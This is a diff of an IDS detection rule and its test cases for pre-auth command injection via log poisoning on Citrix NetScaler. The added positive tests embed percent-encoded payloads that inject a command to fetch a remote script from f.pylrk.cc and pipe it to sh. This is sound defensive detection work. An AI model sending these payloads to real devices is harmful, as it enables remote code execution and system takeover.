@@ -1,7 +1,7 @@
 name: "NetScaler 871001 — Pre-Auth Pitboss Log Poisoning Exploit (CVE-2026-88771, critical)"
 
 rule: >-
-  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR EXPLOIT Citrix NetScaler Pitboss log poisoning in POST body"; flow:to_server,established; http.method; content:"POST"; http.request_body; content:"pitboss"; nocase; content:"PPE"; distance:0; nocase; content:"NSPPE"; distance:0; nocase; pcre:"/(unexpectedly(?:\s+|\+|%0[9ad]|%20)died|missed(?:\s+|\+|%0[9ad]|%20)too(?:\s+|\+|%0[9ad]|%20)many(?:\s+|\+|%0[9ad]|%20)heartbeats).*?NSPPE(?:[\x3b\x7c\x60\x24\x0a\x0d]|%3b|%0[ad]|%26|%7c|%60|%24)/iP"; reference:cve,2026-88771; reference:url,labs.watchtowr.com/oh-look-the-foot-gun-went-off-again-citrix-netscaler-preauth-command-injection-cve-2026-88771/; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/the-pitboss-pipeline-netscaler-log-poisoning-and-a-freebsd-sliver-implant.md; classtype:attempted-admin; priority:1; sid:1000871001; rev:4; metadata:created_at 2026_10_03, updated_at 2026_11_23;)
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR EXPLOIT Citrix NetScaler Pitboss log poisoning in POST body"; flow:to_server,established; http.method; content:"POST"; http.request_body; url_decode; content:"pitboss"; nocase; content:"PPE"; distance:0; nocase; content:"NSPPE"; distance:0; nocase; pcre:"/(?:unexpectedly\s+died|missed\s+too\s+many\s+heartbeats).*?NSPPE(?:[\x3b\x7c\x60\x24\x0a\x0d]|\x26(?![\w.\-]+=))/is"; reference:cve,2026-88771; reference:url,labs.watchtowr.com/oh-look-the-foot-gun-went-off-again-citrix-netscaler-preauth-command-injection-cve-2026-88771/; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/the-pitboss-pipeline-netscaler-log-poisoning-and-a-freebsd-sliver-implant.md; classtype:attempted-admin; priority:1; sid:1000871001; rev:5; metadata:created_at 2026_10_03, updated_at 2026_12_12;)
 
 tests:
   - name: "positive-captured-auth-died-trigger"
@@ -108,3 +108,71 @@ tests:
       headers:
         Content-Type: application/x-www-form-urlencoded
       body: "message=pitboss+PPE+unexpectedly+died+NSPPE&status=normal"
+
+  - name: "positive-percent-encoded-trigger-letters-lowercase-hex"
+    expected_sids: [1000871001]
+    request:
+      client_ip: 203.0.113.15
+      method: POST
+      uri: /p/u/doAuthentication.do
+      port: 80
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+      body: "login=%70itboss%20PPE%20unexpectedly%20died%20%4ESPPE%3bfetch%24%7bIFS%7d-qo-%24%7bIFS%7dhttps%3a%2f%2ff.pylrk.cc%2fi77AMHeTM1Z7892K%2fs%7csh%3b%23%20X"
+
+  - name: "positive-trigger-words-percent-encoded-letter-by-letter"
+    expected_sids: [1000871001]
+    request:
+      client_ip: 203.0.113.15
+      method: POST
+      uri: /p/u/doAuthentication.do
+      port: 80
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+      body: "login=%70%69%74%62%6f%73%73+%50%50%45+%75nexpectedly+died+%4e%53%50%50%45%3bfetch%24%7bIFS%7d-qo-%24%7bIFS%7dhttps%3a%2f%2ff.pylrk.cc%2fi77AMHeTM1Z7892K%2fs%7csh%3b%23+X"
+
+  - name: "positive-encoded-ampersand-background-operator"
+    expected_sids: [1000871001]
+    request:
+      client_ip: 203.0.113.15
+      method: POST
+      uri: /nf/auth/doAuthentication.do
+      port: 80
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+      body: "login=pitboss+PPE+unexpectedly+died+NSPPE%26fetch%24%7bIFS%7d-qo-%24%7bIFS%7dhttps%3a%2f%2ff.pylrk.cc%2fi77AMHeTM1Z7892K%2fs%7csh%3b%23+X"
+
+  - name: "negative-gateway-login-form"
+    expected_sids: []
+    request:
+      client_ip: 203.0.113.15
+      method: POST
+      uri: /p/u/doAuthentication.do
+      port: 80
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+      body: "login=jsmith&passwd=Winter2026%21&savecredentials=false&nsg-x1-logon-button=Log+On"
+
+  - name: "negative-helpdesk-ticket-quoting-pitboss-log-lines"
+    expected_sids: []
+    request:
+      client_ip: 203.0.113.15
+      method: POST
+      uri: /helpdesk/ticket/new
+      port: 80
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+      body: "subject=ADC+HA+failover+after+upgrade&description=ns.log+on+the+secondary+shows+%22pitboss%3A+PPE+0+unexpectedly+died%22+then+%22NSPPE-00+restarted%22+twice+around+03%3A10%3B+core+dump+attached."
+
+  - name: "negative-json-log-paste-with-failure-text"
+    expected_sids: []
+    request:
+      client_ip: 203.0.113.15
+      method: POST
+      uri: /api/tickets
+      port: 80
+      headers:
+        Content-Type: application/json
+      body: '{"note":"pitboss: PPE-0 unexpectedly died; NSPPE-00 restarted; ok"}'
